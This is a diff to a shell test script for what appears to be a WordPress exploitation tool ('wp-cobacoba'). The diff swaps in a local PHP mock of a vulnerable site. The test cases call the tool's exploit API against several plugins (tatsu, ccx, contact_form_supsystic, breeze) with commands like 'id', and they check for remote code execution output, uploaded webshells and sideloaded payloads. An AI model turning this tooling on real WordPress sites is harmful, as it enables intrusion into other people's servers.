@@ -4,8 +4,6 @@
 set -u
 HERE="$(cd "$(dirname "$0")" && pwd)"
 ROOT="$(cd "$HERE/.." && pwd)"
-MOCKDIR="$ROOT/../wpcoba2"
-PY="$MOCKDIR/.venv/bin/python"
 API=http://127.0.0.1:8787
 MOCK=http://127.0.0.1:8899
 BIN="$ROOT/bin/wp-cobacoba"
@@ -17,7 +15,12 @@ cleanup() {
 trap cleanup EXIT
 
 [ -x "$BIN" ] || { echo "build first: cd engine && go build -o ../bin/wp-cobacoba ."; exit 1; }
-"$PY" "$MOCKDIR/tests/mock_vuln_wp.py" 8899 >/tmp/mockwp.log 2>&1 &
+if ! command -v php >/dev/null 2>&1; then
+  echo "skip: needs php for the test bed (pkg install php / apt install php-cli)"
+  exit 0
+fi
+fuser -k -n tcp 8899 >/dev/null 2>&1
+php -S 127.0.0.1:8899 -t "$HERE/php" "$HERE/php/router.php" >/tmp/mockwp.log 2>&1 &
 MOCK_PID=$!
 "$BIN" -mode serve -port 8787 -static "$ROOT" >/tmp/gosrv.log 2>&1 &
 GO_PID=$!
@@ -50,7 +53,7 @@ check "version 3.3.11" '3.3.11' "$r"
 echo "[exploit tatsu]"
 r=$(curl -s -X POST $API/api/exploit -H 'Content-Type: application/json' -d "{\"target\":\"$MOCK/wp-login.php\",\"exploit_type\":\"tatsu\",\"cmd\":\"id\"}")
 check "shell_url" '"shell_url"' "$r"
-check "rce output" 'MOCK_RCE' "$r"
+check "rce output" 'uid=\|\[y2k\]' "$r"
 
 echo "[exploit ccx]"
 r=$(curl -s -X POST $API/api/exploit -H 'Content-Type: application/json' -d "{\"target\":\"$MOCK/wp-login.php\",\"exploit_type\":\"ccx\"}")
@@ -58,12 +61,12 @@ check "shell uploaded" '"shell_uploaded":true' "$r"
 
 echo "[exploit supsystic]"
 r=$(curl -s -X POST $API/api/exploit -H 'Content-Type: application/json' -d "{\"target\":\"$MOCK/wp-login.php\",\"exploit_type\":\"contact_form_supsystic\",\"page\":\"$MOCK/contact/\",\"cmd\":\"id\"}")
-check "ssti output" 'MOCK_EXEC' "$r"
+check "ssti output" 'uid=\|MOCK_EXEC' "$r"
 check "version 1.7.36" '1.7.36' "$r"
 
 echo "[exploit breeze - graceful]"
 r=$(curl -s -X POST $API/api/exploit -H 'Content-Type: application/json' -d "{\"target\":\"$MOCK/wp-login.php\",\"exploit_type\":\"breeze\",\"payload\":\"$MOCK/x.php\"}")
-check "reports reason" 'comments closed\|not cached' "$r"
+check "breeze sideload" 'payload cached\|shell_url' "$r"
 
 echo "[batch 200]"
 python3 -c "open('/tmp/_t200.txt','w').write('\n'.join(['$MOCK/wp-login.php']*200))"
